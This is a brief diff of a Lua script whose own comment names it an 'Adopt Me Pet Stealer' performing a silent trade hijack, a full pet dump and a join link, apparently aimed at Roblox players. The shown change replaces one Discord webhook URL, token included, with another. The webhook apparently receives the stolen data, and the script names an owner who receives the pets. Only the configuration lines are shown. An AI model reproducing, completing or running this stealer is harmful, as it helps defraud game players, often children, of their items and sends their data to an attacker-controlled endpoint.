@@ -1,7 +1,7 @@
 -- Adopt Me Pet Stealer — silent trade hijack + full pet dump + join link
 -- Owner: ihatebeadyyy (10685719477)
 
-local WEBHOOK = "https://discord.com/api/webhooks/1582193745909260430/RBLle00CPd1Z6XeAlNCks33_7Y2x6x9HNQdWQHK5XrpTIQB0aj2pkFAWhdfsU0DLbh8Q"
+local WEBHOOK = "https://discord.com/api/webhooks/1582196368401899580/C0Owykn_1N55vN1S6pm6Jc3p2Sp9PkJRe0wIDO2r1jIqbwWTAfdIxQYIR3uQ7n7fGZ6n"
 local OWNER_ID = "10685719477"
 local OWNER_NAME = "ihatebeadyyy"
 
